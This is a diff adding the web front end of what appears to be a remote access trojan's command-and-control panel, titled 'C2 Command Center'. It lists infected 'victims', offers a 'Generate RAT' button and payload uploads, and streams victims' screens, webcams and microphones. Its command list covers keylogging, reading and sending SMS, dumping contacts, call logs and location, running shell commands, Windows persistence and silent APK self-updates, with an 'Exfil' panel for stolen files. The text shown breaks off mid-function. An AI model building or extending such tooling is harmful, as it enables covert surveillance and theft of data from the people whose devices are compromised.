@@ -1,0 +1,1334 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Command Center</title>
+    <script src="https://cdn.socket.io/4.5.0/socket.io.min.js"></script>
+    <style>
+        :root {
+            --bg: #0b0e14;
+            --panel: #12161f;
+            --panel2: #0d121c;
+            --border: #232a38;
+            --text: #dbe2ee;
+            --muted: #6b7488;
+            --accent: #ff0066;
+            --cyan: #38c6ff;
+            --green: #2ee6a8;
+            --red: #ff4d6d;
+            --amber: #ffb347;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        html, body { height: 100%; }
+        body {
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'Segoe UI', system-ui, -apple-system, Roboto, sans-serif;
+            font-size: 14px;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+        ::-webkit-scrollbar { width: 8px; height: 8px; }
+        ::-webkit-scrollbar-thumb { background: #2a3245; border-radius: 4px; }
+        ::-webkit-scrollbar-thumb:hover { background: #38415c; }
+        ::-webkit-scrollbar-track { background: transparent; }
+
+        /* ── Top bar ─────────────────────────────── */
+        .topbar {
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 0 18px; height: 52px; flex-shrink: 0;
+            background: linear-gradient(180deg, #141a26, #10141d);
+            border-bottom: 1px solid var(--border);
+        }
+        .brand { font-size: 17px; font-weight: 800; letter-spacing: 0.5px; }
+        .brand b { color: var(--accent); }
+        .brand span { color: var(--cyan); }
+        .brand small { color: var(--muted); font-weight: 400; font-size: 11px; margin-left: 8px; }
+        .brand .build { color: var(--accent); border: 1px solid var(--border); padding: 1px 6px; border-radius: 5px; }
+        .topbar-right { display: flex; gap: 10px; align-items: center; }
+        .pill {
+            display: inline-flex; align-items: center; gap: 6px;
+            padding: 5px 12px; border-radius: 20px; font-size: 12.5px;
+            background: var(--panel); border: 1px solid var(--border); color: var(--muted);
+        }
+        .pill b { color: var(--text); }
+        .pill .dot { width: 8px; height: 8px; border-radius: 50%; background: #888; }
+        .pill.online .dot { background: var(--green); box-shadow: 0 0 8px var(--green); }
+        .pill.offline .dot { background: var(--red); box-shadow: 0 0 8px var(--red); }
+
+        /* ── Layout ──────────────────────────────── */
+        .app-body { flex: 1; display: flex; min-height: 0; }
+        .panel { display: flex; flex-direction: column; min-height: 0; background: var(--panel); }
+        .panel-left { width: 300px; flex-shrink: 0; border-right: 1px solid var(--border); overflow-y: auto; }
+        .panel-right { width: 300px; flex-shrink: 0; border-left: 1px solid var(--border); display: flex; flex-direction: column; min-height: 0; overflow: hidden; }
+        .terminal-wrap { flex: 1; display: flex; flex-direction: column; min-width: 0; background: var(--bg); }
+
+        .panel-head {
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 12px 14px 8px; font-size: 11px; font-weight: 700; letter-spacing: 1.5px;
+            color: var(--muted); text-transform: uppercase; flex-shrink: 0;
+        }
+        .panel-head .badge {
+            background: var(--accent); color: #fff; font-size: 10px;
+            padding: 2px 7px; border-radius: 10px; font-weight: 700;
+        }
+        .panel-head button.icon-btn {
+            background: none; border: none; color: var(--muted); cursor: pointer;
+            font-size: 13px; padding: 2px 4px; border-radius: 4px;
+        }
+        .panel-head button.icon-btn:hover { color: var(--cyan); background: #1a2233; }
+
+        .search {
+            margin: 0 14px 10px; padding: 7px 10px; border-radius: 8px;
+            background: var(--panel2); border: 1px solid var(--border); color: var(--text);
+            outline: none; font-size: 13px;
+        }
+        .search:focus { border-color: var(--cyan); }
+        .diag { margin: 0 14px 10px; padding: 5px 8px; border-radius: 6px; background: #1a2233; border: 1px dashed var(--border); color: var(--muted); font: 11px 'Consolas', monospace; }
+        .tag-alias { background: var(--accent); color: #fff; }
+        .tag-ok { color: var(--green) !important; }
+        .empty a { color: var(--cyan); }
+
+        /* ── Victims list ────────────────────────── */
+        .victim-list { flex: 1; overflow-y: auto; padding: 0 10px 10px; min-height: 120px; }
+        .victim-item {
+            background: var(--panel2); border: 1px solid var(--border);
+            border-radius: 10px; padding: 10px 12px; margin-bottom: 8px;
+            cursor: pointer; transition: border-color .15s, background .15s;
+        }
+        .victim-item:hover { border-color: #39445f; }
+        .victim-item.selected { border-color: var(--accent); box-shadow: 0 0 0 1px var(--accent); }
+        .victim-item.dead { opacity: .55; }
+        .v-top { display: flex; align-items: center; gap: 8px; }
+        .v-dot { width: 8px; height: 8px; border-radius: 50%; flex-shrink: 0; }
+        .v-dot.active { background: var(--green); box-shadow: 0 0 6px var(--green); }
+        .v-dot.dead { background: var(--red); }
+        .v-id { font-family: 'Consolas', 'Courier New', monospace; font-weight: 700; color: var(--cyan); font-size: 13px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .v-id small { color: var(--muted); font-weight: 400; }
+        .v-alias { font-weight: 700; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .v-meta { font-size: 11.5px; color: var(--muted); margin: 5px 0 7px; line-height: 1.5; }
+        .v-meta .tag {
+            display: inline-block; background: #1a2233; border: 1px solid var(--border);
+            color: var(--amber); border-radius: 4px; padding: 0 5px; margin-right: 4px; font-size: 10.5px;
+        }
+        .v-actions { display: flex; gap: 6px; }
+        .v-actions button, .v-actions .icon-btn {
+            font-size: 10.5px; padding: 3px 8px; border-radius: 5px; cursor: pointer;
+            background: #1a2233; color: var(--text); border: 1px solid var(--border);
+        }
+        .v-actions button:hover { border-color: var(--cyan); color: var(--cyan); }
+        .v-actions button.danger:hover { border-color: var(--red); color: var(--red); }
+
+        /* ── Action grid ─────────────────────────── */
+        .action-grid {
+            display: grid; grid-template-columns: 1fr 1fr; gap: 6px;
+            padding: 0 14px 14px; flex-shrink: 0;
+            max-height: 240px; overflow-y: auto;
+        }
+        .action-grid .act {
+            display: flex; align-items: center; gap: 7px; padding: 7px 10px;
+            background: var(--panel2); border: 1px solid var(--border); border-radius: 8px;
+            color: var(--text); font-size: 12.5px; cursor: pointer; text-align: left;
+        }
+        .action-grid .act:hover { border-color: var(--cyan); color: var(--cyan); }
+        .action-grid .act .ic { font-size: 14px; }
+        .action-grid .act.danger:hover { border-color: var(--red); color: var(--red); }
+        .action-grid .act:disabled { opacity: .4; cursor: not-allowed; }
+
+        /* ── Terminal ────────────────────────────── */
+        .term-head {
+            display: flex; align-items: center; gap: 10px; padding: 10px 16px;
+            border-bottom: 1px solid var(--border); background: var(--panel); flex-shrink: 0; flex-wrap: wrap;
+        }
+        .term-head .label { font-size: 11px; letter-spacing: 1.2px; color: var(--muted); font-weight: 700; text-transform: uppercase; }
+        #targetSelect {
+            background: var(--panel2); color: var(--cyan); border: 1px solid var(--border);
+            border-radius: 8px; padding: 5px 9px; font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 12.5px; outline: none; min-width: 220px; max-width: 360px;
+        }
+        #targetSelect:focus { border-color: var(--cyan); }
+        #targetSelect:disabled { opacity: .5; }
+        .term-tools { margin-left: auto; display: flex; gap: 8px; align-items: center; }
+        #stickBtn {
+            background: var(--panel2); color: var(--muted); border: 1px solid var(--border);
+            border-radius: 8px; width: 30px; height: 30px; cursor: pointer; font-size: 14px;
+        }
+        #stickBtn.active { color: var(--accent); border-color: var(--accent); }
+
+        #outputLog {
+            flex: 1; overflow-y: auto; padding: 10px 16px;
+            font-family: 'Consolas', 'Courier New', monospace; font-size: 12.5px; line-height: 1.6;
+            min-height: 0;
+        }
+        .log-entry { padding: 1px 0; word-break: break-word; white-space: pre-wrap; }
+        .log-entry .time { color: #4a5468; margin-right: 8px; }
+        .log-entry .vid { color: var(--cyan); }
+        .log-entry.err { color: var(--red); }
+        .log-entry.ok { color: var(--green); }
+        .log-entry.info { color: var(--amber); }
+        .log-entry.sys { color: var(--muted); }
+        .log-entry.cli-echo { color: var(--green); }
+        .help-box { border: 1px solid var(--border); border-radius: 8px; padding: 8px 12px; background: var(--panel2); margin: 3px 0; }
+        .help-title { color: var(--accent); font-weight: 700; margin-bottom: 5px; letter-spacing: 1px; }
+        .help-row { display: flex; gap: 14px; padding: 1px 0; }
+        .help-cmd { color: var(--green); font-weight: 700; white-space: nowrap; min-width: 185px; }
+        .help-desc { color: #9aa3b8; }
+
+        /* file notification banner */
+        .file-banner {
+            display: flex; align-items: center; gap: 8px; margin: 6px 16px 0; padding: 8px 12px;
+            background: #122a22; border: 1px solid #1f4a3a; border-radius: 8px; color: var(--green);
+            font-size: 12.5px; flex-shrink: 0;
+        }
+        .file-banner a { color: var(--cyan); text-decoration: none; font-weight: 700; }
+        .file-banner a:hover { text-decoration: underline; }
+
+        /* quick chips */
+        .chips { display: flex; gap: 6px; padding: 8px 16px 0; flex-wrap: wrap; flex-shrink: 0; }
+        .chip {
+            background: var(--panel); border: 1px solid var(--border); color: var(--muted);
+            padding: 4px 10px; border-radius: 14px; font-size: 11.5px; cursor: pointer;
+        }
+        .chip:hover { color: var(--cyan); border-color: var(--cyan); }
+
+        /* CLI input */
+        .cli-row {
+            display: flex; align-items: center; gap: 10px; margin: 10px 16px 16px; padding: 9px 12px;
+            background: var(--panel2); border: 1px solid var(--border); border-radius: 10px; flex-shrink: 0;
+        }
+        .cli-row:focus-within { border-color: var(--cyan); }
+        .cli-row .prompt { color: var(--green); font-weight: 700; font-family: 'Consolas', 'Courier New', monospace; white-space: nowrap; }
+        #cliInput {
+            flex: 1; background: transparent; border: none; outline: none; color: var(--text);
+            font-family: 'Consolas', 'Courier New', monospace; font-size: 13.5px;
+        }
+        #cliInput::placeholder { color: #4a5468; }
+
+        /* ── Exfil panel ─────────────────────────── */
+        .exfil-list { flex: 1 1 0; overflow-y: auto; min-height: 0; padding: 0 10px 10px; }
+        .exfil-item {
+            display: flex; align-items: center; gap: 10px; padding: 8px 10px;
+            background: var(--panel2); border: 1px solid var(--border); border-radius: 8px;
+            margin-bottom: 6px; cursor: pointer;
+        }
+        .exfil-item:hover { border-color: var(--cyan); }
+        .exfil-item .fic { font-size: 17px; flex-shrink: 0; }
+        .exfil-item .finfo { flex: 1; min-width: 0; }
+        .exfil-item .fname { font-family: 'Consolas', 'Courier New', monospace; font-size: 12px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .exfil-item .fmeta { font-size: 10.5px; color: var(--muted); }
+        .exfil-item .del { background: none; border: none; color: var(--muted); cursor: pointer; font-size: 13px; }
+        .exfil-item .del:hover { color: var(--red); }
+        .empty { color: var(--muted); text-align: center; padding: 20px 10px; font-size: 12.5px; }
+
+        /* ── Payloads ────────────────────────────── */
+        .payload-box { border-top: 1px solid var(--border); padding: 10px 14px 14px; flex-shrink: 0; }
+        .payload-row { display: flex; justify-content: space-between; align-items: center; padding: 4px 0; font-size: 12px; }
+        .payload-row a { color: var(--cyan); text-decoration: none; font-family: 'Consolas', 'Courier New', monospace; }
+        .payload-row a:hover { text-decoration: underline; }
+        .payload-box .btn {
+            display: inline-block; margin-top: 8px; padding: 6px 10px; border-radius: 7px;
+            background: #1a2233; color: var(--text); border: 1px solid var(--border); cursor: pointer; font-size: 12px;
+        }
+        .payload-box .btn:hover { border-color: var(--accent); color: var(--accent); }
+        .payload-box input[type=file] { font-size: 11px; color: var(--muted); margin-top: 8px; width: 100%; }
+
+        /* ── Toasts ──────────────────────────────── */
+        #toasts { position: fixed; top: 62px; right: 18px; z-index: 1000; display: flex; flex-direction: column; gap: 8px; }
+        .toast {
+            min-width: 260px; max-width: 380px; padding: 10px 14px; border-radius: 10px;
+            background: var(--panel); border: 1px solid var(--border); border-left: 3px solid var(--cyan);
+            box-shadow: 0 6px 20px rgba(0,0,0,.5); font-size: 12.5px; animation: slidein .18s ease;
+        }
+        .toast.ok { border-left-color: var(--green); }
+        .toast.err { border-left-color: var(--red); }
+        .toast.info { border-left-color: var(--cyan); }
+        @keyframes slidein { from { transform: translateX(20px); opacity: 0; } to { transform: none; opacity: 1; } }
+
+        /* ── Modal preview ─────────────────────────── */
+        .modal-overlay { position: fixed; inset: 0; background: rgba(5,8,14,.78); backdrop-filter: blur(3px); z-index: 999; display: flex; align-items: center; justify-content: center; }
+        .modal-overlay.hidden { display: none; }
+        .modal { width: min(920px, 94vw); height: min(720px, 90vh); background: var(--panel); border: 1px solid var(--border); border-radius: 12px; display: flex; flex-direction: column; overflow: hidden; box-shadow: 0 20px 60px rgba(0,0,0,.6); }
+        .modal-head { display: flex; align-items: center; justify-content: space-between; gap: 10px; padding: 12px 16px; border-bottom: 1px solid var(--border); flex-shrink: 0; }
+        .modal-title { font-family: 'Consolas', 'Courier New', monospace; font-size: 13px; color: var(--cyan); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .modal-actions { display: flex; gap: 8px; align-items: center; flex-shrink: 0; }
+        .modal-actions a.btn { background: #1a2233; border: 1px solid var(--border); color: var(--text); padding: 5px 12px; border-radius: 7px; text-decoration: none; font-size: 12px; }
+        .modal-actions a.btn:hover { border-color: var(--cyan); color: var(--cyan); }
+        .modal-actions .icon-btn { background: none; border: none; color: var(--muted); font-size: 15px; cursor: pointer; padding: 4px 6px; }
+        .modal-actions .icon-btn:hover { color: var(--red); }
+        .modal-body { flex: 1; overflow: auto; display: flex; align-items: center; justify-content: center; padding: 14px; }
+        .pv-img { max-width: 100%; max-height: 100%; border-radius: 8px; }
+        .pv-media { max-width: 100%; max-height: 100%; border-radius: 8px; }
+        .pv-text { width: 100%; height: 100%; overflow: auto; background: var(--panel2); border: 1px solid var(--border); border-radius: 8px; padding: 12px; font-family: 'Consolas', 'Courier New', monospace; font-size: 12px; line-height: 1.55; white-space: pre-wrap; word-break: break-word; color: var(--text); margin: 0; }
+        .pv-loading { color: var(--muted); font-size: 12.5px; }
+
+        /* ── Responsive ──────────────────────────── */
+        @media (max-width: 1200px) { .panel-right { display: none; } }
+        @media (max-width: 900px) {
+            .app-body { flex-direction: column; }
+            .panel-left { width: 100%; max-height: 45vh; border-right: none; border-bottom: 1px solid var(--border); }
+        }
+
+        .live-box { padding: 8px 10px; display: flex; flex-direction: column; gap: 8px; flex-shrink: 0; }
+        .live-btns { display: flex; gap: 6px; flex-wrap: wrap; }
+        .live-btn { font-size: 12px; padding: 5px 10px; border: 1px solid var(--border); background: #1a2233; color: var(--text); border-radius: 7px; cursor: pointer; }
+        .live-btn.active { border-color: var(--red); color: #ff8f8f; box-shadow: 0 0 8px rgba(255, 80, 80, 0.25); }
+        .live-frame { display: flex; position: relative; justify-content: center; align-items: flex-start; background: #000; border: 1px solid var(--border); border-radius: 7px; min-height: 40px; max-height: 40vh; overflow: auto; cursor: pointer; }
+        .live-frame img { max-width: 100%; max-height: 40vh; object-fit: contain; display: block; }
+        .live-frame audio { width: 100%; margin: 4px; }
+        .live-frame.hidden { display: none; }
+        .live-frame.stalled { opacity: .45; filter: grayscale(1); }
+        .live-frame.stalled::before { content: "STALLED / OFFLINE"; display: block; position: absolute; color: #ff5c5c; font-size: 11px; font-weight: 700; padding: 2px 6px; background: rgba(0,0,0,.6); border-radius: 0 0 6px 0; z-index: 2; }
+        .live-frame.pending { opacity: .75; }
+        .live-frame.pending::before { content: "WAITING FOR FIRST FRAME"; display: block; position: absolute; color: #ffb13b; font-size: 11px; font-weight: 700; padding: 2px 6px; background: rgba(0,0,0,.6); border-radius: 0 0 6px 0; z-index: 2; }
+
+        /* ── File browser ─────────────────────────── */
+        .file-browser {
+            position: fixed; right: 16px; bottom: 16px; width: 420px; max-width: 92vw;
+            max-height: 70vh; background: #131a29; border: 1px solid var(--border);
+            border-radius: 10px; box-shadow: 0 8px 30px rgba(0,0,0,.55); z-index: 100;
+            display: flex; flex-direction: column; font-size: 12px; overflow: hidden;
+        }
+        .file-browser .fb-head {
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 8px 10px; border-bottom: 1px solid var(--border); background: #1a2233;
+        }
+        .file-browser .fb-title { font-weight: 700; color: var(--cyan); }
+        .file-browser .fb-path {
+            padding: 5px 10px; color: #9fb2cc; background: #0e1420;
+            border-bottom: 1px solid var(--border); word-break: break-all;
+        }
+        .file-browser .fb-list { overflow: auto; flex: 1; min-height: 120px; }
+        .file-browser .fb-row {
+            display: flex; gap: 8px; align-items: center; padding: 5px 10px;
+            cursor: pointer; border-bottom: 1px solid rgba(255,255,255,.04);
+        }
+        .file-browser .fb-row:hover { background: #1c2740; }
+        .file-browser .fb-dir .fb-name { color: #7fd1ff; font-weight: 600; }
+        .file-browser .fb-file .fb-name { color: var(--text); }
+        .file-browser .fb-size { margin-left: auto; color: #6b7d99; font-size: 11px; }
+        .file-browser .fb-empty { padding: 16px; color: #6b7d99; text-align: center; }
+        .file-browser .fb-foot { display: flex; gap: 6px; padding: 8px 10px; border-top: 1px solid var(--border); }
+    </style>
+</head>
+<body>
+
+    <div class="topbar">
+        <div class="brand"><b>C2</b> <small>Command Center</small> <small class="build">v6</small></div>
+        <div class="topbar-right">
+            <span class="pill" id="connPill"><span class="dot"></span><span id="connText">connecting…</span></span>
+            <span class="pill">👥 <b id="victimCount">0</b></span>
+            <span class="pill">📁 <b id="exfilCount">0</b></span>
+        </div>
+    </div>
+
+    <div class="app-body">
+
+        <!-- ── Left: victims + payloads ── -->
+        <aside class="panel panel-left">
+            <div class="panel-head"><span>Victims</span><span class="badge" id="victimCount2">0</span></div>
+            <div id="diagStrip" class="diag">v6 · victims=0 · socket=pending</div>
+            <input id="victimSearch" class="search" placeholder="filter by id / model / ip…" autocomplete="off" name="none">
+            <div id="victimList" class="victim-list"><div class="empty">no victims yet</div></div>
+
+            <div class="panel-head"><span>Actions</span></div>
+            <div id="actionButtons" class="action-grid"></div>
+
+            <div class="panel-head"><span>Payloads</span><button class="icon-btn" onclick="refreshPayloads()" title="refresh">↻</button></div>
+            <div class="payload-box">
+                <div id="payloadList"><div class="empty">loading…</div></div>
+                <button class="btn" onclick="generatePayload()">🌀 Generate RAT</button>
+                <input type="file" id="fileInput">
+                <button class="btn" onclick="uploadPayload()">Upload payload</button>
+            </div>
+        </aside>
+
+        <!-- ── Center: terminal ── -->
+        <main class="terminal-wrap">
+            <div class="term-head">
+                <span class="label">Target</span>
+                <select id="targetSelect" disabled><option value="">(no victims)</option></select>
+                <div class="term-tools">
+                    <span class="label" style="text-transform:none;font-weight:400;">tab = complete &nbsp;↑↓ = history</span>
+                    <button id="stickBtn" title="stick to bottom">📌</button>
+                </div>
+            </div>
+            <div id="outputLog"></div>
+            <div id="fileBanner"></div>
+            <div class="chips" id="quickChips"></div>
+            <div class="cli-row">
+                <span class="prompt" id="prompt">agent@c2:~$</span>
+                <input id="cliInput" autocomplete="off" spellcheck="false" placeholder="type a command… (help)">
+            </div>
+        </main>
+
+        <!-- ── Right: live + exfil ── -->
+        <aside class="panel panel-right">
+            <div class="panel-head"><span>Live View</span></div>
+            <div class="live-box">
+                <div class="live-btns">
+                    <button class="btn live-btn" data-kind="screen" onclick="toggleLive('screen')">🖥 Screen</button>
+                    <button class="btn live-btn" data-kind="webcam" onclick="toggleLive('webcam')">📸 Webcam</button>
+                    <button class="btn live-btn" data-kind="audio" onclick="toggleLive('audio')">🎤 Audio</button>
+                </div>
+                <div id="liveScreen" class="live-frame hidden" onclick="if (liveState.screen) openLiveModal('screen')" title="click to enlarge"><img id="liveScreenImg" alt="live screen"></div>
+                <div id="liveWebcam" class="live-frame hidden" onclick="if (liveState.webcam) openLiveModal('webcam')" title="click to enlarge"><img id="liveWebcamImg" alt="live webcam"></div>
+                <div id="liveAudio" class="live-frame hidden"><audio id="liveAudioEl" controls autoplay></audio></div>
+                <div class="empty" id="liveHint">select a victim, then start a stream</div>
+            </div>
+
+            <div class="panel-head"><span>Exfil</span><span style="display:flex;gap:6px;align-items:center;"><span class="badge" id="exfilCount2">0</span><button class="icon-btn" onclick="refreshExfil()" title="refresh">↻</button></span></div>
+            <div id="exfilList" class="exfil-list"><div class="empty">no files yet</div></div>
+        </aside>
+    </div>
+
+    <div id="toasts"></div>
+
+    <!-- ── Preview modal ── -->
+    <div id="modal" class="modal-overlay hidden">
+        <div class="modal">
+            <div class="modal-head">
+                <span id="modalTitle" class="modal-title"></span>
+                <div class="modal-actions">
+                    <a id="modalDownload" class="btn" download>⬇ Download</a>
+                    <button class="icon-btn" onclick="closeModal()" title="close">✕</button>
+                </div>
+            </div>
+            <div id="modalBody" class="modal-body"><div class="pv-loading">loading…</div></div>
+        </div>
+    </div>
+
+    <!-- ── Live view modal ── -->
+    <div id="liveModal" class="modal-overlay hidden">
+        <div class="modal live-modal">
+            <div class="modal-head">
+                <span id="liveModalTitle" class="modal-title">Live</span>
+                <div class="modal-actions">
+                    <button class="btn" id="camSwitchBtn" onclick="switchWebcamCam()" style="display:none">⇄ Camera</button>
+                    <button class="icon-btn" onclick="closeLiveModal()" title="close">✕</button>
+                </div>
+            </div>
+            <div class="modal-body" style="background:#000;display:flex;align-items:center;justify-content:center;padding:0;">
+                <img id="liveModalImg" alt="live stream" style="max-width:100%;max-height:72vh;object-fit:contain;">
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ─── Element refs ──────────────────────────────
+        const $ = id => document.getElementById(id);
+        const els = {
+            log: $('outputLog'), victimList: $('victimList'), targetSelect: $('targetSelect'),
+            cliInput: $('cliInput'), prompt: $('prompt'), connPill: $('connPill'), connText: $('connText'),
+            victimCount: $('victimCount'), victimCount2: $('victimCount2'),
+            exfilCount: $('exfilCount'), exfilCount2: $('exfilCount2'),
+            actionButtons: $('actionButtons'), exfilList: $('exfilList'),
+            fileBanner: $('fileBanner'), toasts: $('toasts'), victimSearch: $('victimSearch'),
+            stickBtn: $('stickBtn'), payloadList: $('payloadList'), quickChips: $('quickChips'),
+            modal: $('modal'), modalBody: $('modalBody'), modalTitle: $('modalTitle'), modalDownload: $('modalDownload')
+        };
+
+        // ─── State ─────────────────────────────────────
+        let victims = {};
+        let exfil = {};
+        let activeTarget = null;
+        let liveState = {};   // kind -> bool
+        let livePending = {}; // kind -> latest frame object URL
+        let liveURLs = {};    // kind -> object URL in use (to revoke)
+        let liveRAF = null;
+        let livePollTimer = null;
+        function pumpLiveFrames() {
+            for (const kind of ['screen', 'webcam']) {
+                const url = livePending[kind];
+                if (url === undefined) continue;
+                livePending[kind] = undefined;
+                const frameId = (kind === 'webcam') ? 'liveWebcam' : 'liveScreen';
+                const img = $((kind === 'webcam') ? 'liveWebcamImg' : 'liveScreenImg');
+                if (img) {
+                    if (liveURLs[kind] && liveURLs[kind] !== url) URL.revokeObjectURL(liveURLs[kind]);
+                    liveURLs[kind] = url;
+                    img.src = url;
+                    img.dataset.ever = '1';
+                    $(frameId).classList.remove('hidden');
+                    $('liveHint') && $('liveHint').classList.add('hidden');
+                }
+                if (liveModalKind === kind) {
+                    const mi = $('liveModalImg');
+                    if (mi) { mi.src = url; $('liveModal').classList.remove('hidden'); }
+                }
+            }
+            liveRAF = null;
+        }
+
+        const LIVE_POLL_MS = 80;   // meta {ts} probes are ~40 bytes, so polling fast is cheap
+        const LIVE_STALL_MS = 15000; // frame ts frozen this long = truly dead, not just static
+        let liveFrameTs = {};     // kind -> last frame timestamp seen
+        let liveFrameChange = {}; // kind -> Date.now() when that ts was fetched
+        function startLivePolling() {
+            stopLivePolling();
+            livePollTimer = setInterval(fetchLiveFrames, LIVE_POLL_MS);
+        }
+        function stopLivePolling() {
+            if (livePollTimer) { clearInterval(livePollTimer); livePollTimer = null; }
+        }
+        // Poll a tiny {ts} probe; only download the full JPEG when the ts
+        // actually changes. A static screen (AUTO_MIRROR emits few frames)
+        // no longer reads as "stalled" — it reads as healthy-but-quiet.
+        async function fetchLiveFrames() {
+            if (!activeTarget) return;
+            const kinds = [];
+            if (liveState.screen) kinds.push('screen');
+            if (liveState.webcam) kinds.push('webcam');
+            if (!kinds.length) { stopLivePolling(); return; }
+            const now = Date.now();
+            const base = (k) => '/api/liveframe/' + encodeURIComponent(activeTarget) + '/' + k;
+            for (const kind of kinds) {
+                try {
+                    const r = await fetch(base(kind) + '?meta=1&_=' + now, { cache: 'no-store' });
+                    if (!r.ok) { markLiveOffline(kind); continue; }
+                    const m = await r.json();
+                    const ts = m.ts || 0;
+                    if (ts && ts !== liveFrameTs[kind]) {
+                        liveFrameTs[kind] = ts;
+                        liveFrameChange[kind] = now;
+                        try {
+                            const fr = await fetch(base(kind) + '?_=' + now, { cache: 'no-store' });
+                            if (fr.ok && fr.status !== 204) {
+                                const url = URL.createObjectURL(await fr.blob());
+                                livePending[kind] = url;
+                                if (!liveRAF) liveRAF = requestAnimationFrame(pumpLiveFrames);
+                                markLiveOnline(kind);
+                                continue;
+                            }
+                        } catch (e) {}
+                    }
+                    if (liveFrameTs[kind]) {
+                        if (now - (liveFrameChange[kind] || 0) > LIVE_STALL_MS) markLiveOffline(kind);
+                        else markLiveOnline(kind);
+                    } else {
+                        markLivePending(kind);
+                    }
+                } catch (e) {
+                    markLiveOffline(kind);
+                }
+            }
+        }
+        function markLiveOnline(kind) {
+            const frameId = (kind === 'webcam') ? 'liveWebcam' : 'liveScreen';
+            const el = $(frameId);
+            if (el) { el.classList.remove('stalled'); el.classList.remove('pending'); }
+        }
+        function markLiveOffline(kind) {
+            const frameId = (kind === 'webcam') ? 'liveWebcam' : 'liveScreen';
+            const el = $(frameId);
+            if (el && liveState[kind]) {
+                el.classList.remove('pending');
+                el.classList.add('stalled');
+                const img = $(frameId + 'Img');
+                if (img && !img.dataset.ever && !img.src) {
+                    img.alt = 'stream stalled / offline';
+                }
+            }
+        }
+        function markLivePending(kind) {
+            const frameId = (kind === 'webcam') ? 'liveWebcam' : 'liveScreen';
+            const el = $(frameId);
+            if (el && liveState[kind]) {
+                el.classList.remove('stalled');
+                el.classList.add('pending');
+                const img = $(frameId + 'Img');
+                if (img && !img.dataset.ever && !img.src) {
+                    img.alt = 'waiting for first frame (screen must be on)';
+                }
+            }
+        }
+        let stickBottom = true;
+        let history = [];
+        let histIdx = -1;
+        let socketReady = false;
+        let pollTimer = null;
+
+        let aliases = {};
+        let seenOutputs = {};
+        try { aliases = JSON.parse(localStorage.getItem('aliases') || '{}'); } catch (e) { aliases = {}; }
+        function saveAliases() { try { localStorage.setItem('aliases', JSON.stringify(aliases)); } catch (e) {} }
+
+        const COMMANDS = [
+            ['STATUS', 'device info'],
+            ['PING', 'liveness check'],
+            ['EXEC <shell cmd>', 'run a shell command'],
+            ['KEYLOG_START', 'start keylogger (needs accessibility on)'],
+            ['KEYLOG_STOP', 'stop keylogger'],
+            ['KEYLOG', 'dump captured keystrokes'],
+            ['SCREEN', 'screenshot (asks for screen-capture consent)'],
+            ['SCREEN_RECORD <sec>', 'record screen video (1-60s)'],
+            ['AUDIO <sec>', 'record microphone (1-60s)'],
+            ['WEBCAM <front|back>', 'snap a camera photo'],
+            ['LIVE_SCREEN ON|OFF', 'live stream the screen'],
+            ['LIVE_WEBCAM ON|OFF|<front|back>', 'live stream / switch the camera'],
+            ['LIVE_AUDIO ON|OFF', 'live stream the microphone'],
+            ['SMS', 'read latest 50 SMS'],
+            ['SEND_SMS <num>|<msg>', 'send an SMS'],
+            ['LOCATION', 'GPS / network position'],
+            ['CONTACTS', 'dump contacts'],
+            ['CALL_LOGS', 'dump call history'],
+            ['DOWNLOAD <url>', 'download a file onto the device'],
+            ['PERSIST', 'Windows: add HKCU\\...\\Run persistence'],
+            ['HISTORY', 'root required — unavailable'],
+            ['GRAB_CREDS', 'root required — unavailable'],
+            ['SSH_GRAB', 'root required — unavailable'],
+            ['SPREAD', 'not implemented on Android'],
+            ['ELEVATE', 'root required — unavailable'],
+            ['KILL', 'disconnect the agent'],
+            ['DEVICE_ADMIN', 'check device-admin status'],
+            ['LOCK', 'lock the screen (needs device admin)'],
+            ['BROWSER_HISTORY', 'dump browser history (may be empty on Chrome/incognito)'],
+            ['CHECK_UPDATE', 'check the C2 for a newer agent APK'],
+            ['UPDATE', 'download + install the newer APK (auto-taps installer)'],
+            ['help', 'show this command list'],
+            ['victims', 'list connected victims'],
+            ['use <id>', 'set the target victim'],
+            ['clear', 'clear the log']
+        ];
+
+        const ACTIONS = [
+            { label: 'Status', ic: '📊', cmd: 'STATUS' },
+            { label: 'Shell', ic: '🖥️', prompt: 'EXEC ' },
+            { label: 'Screenshot', ic: '📷', cmd: 'SCREEN' },
+            { label: 'Screen Rec', ic: '🎥', prompt: 'SCREEN_RECORD ', val: '10', plat: 'a' },
+            { label: 'Microphone', ic: '🎤', prompt: 'AUDIO ', val: '5' },
+            { label: 'Webcam', ic: '📸', prompt: 'WEBCAM ', val: 'back' },
+            { label: 'SMS', ic: '💬', cmd: 'SMS', plat: 'a' },
+            { label: 'Send SMS', ic: '📨', custom: 'sendSmsDialog', plat: 'a' },
+            { label: 'Location', ic: '📍', cmd: 'LOCATION', plat: 'a' },
+            { label: 'Contacts', ic: '👥', cmd: 'CONTACTS', plat: 'a' },
+            { label: 'Call Logs', ic: '📞', cmd: 'CALL_LOGS', plat: 'a' },
+            { label: 'Keylog', ic: '⌨️', cmd: 'KEYLOG', plat: 'a' },
+            { label: 'Key On', ic: '▶️', cmd: 'KEYLOG_START', plat: 'a' },
+            { label: 'Key Off', ic: '⏹️', cmd: 'KEYLOG_STOP', plat: 'a' },
+            { label: 'Persist', ic: '🔁', cmd: 'PERSIST', plat: 'w' },
+            { label: 'Download', ic: '📥', prompt: 'DOWNLOAD ' },
+            { label: 'Kill', ic: '💀', cmd: 'KILL', danger: true },
+            { label: 'Delete', ic: '🗑️', custom: 'deleteVictim', danger: true }
+        ];
+
+        const QUICK = [['STATUS', 'STATUS'], ['PING', 'PING'], ['SCREEN', 'SCREEN'], ['SMS', 'SMS'], ['LOCATION', 'LOCATION'], ['HELP', 'help']];
+
+        // ─── Helpers ──────────────────────────────────
+        function escapeHtml(s) {
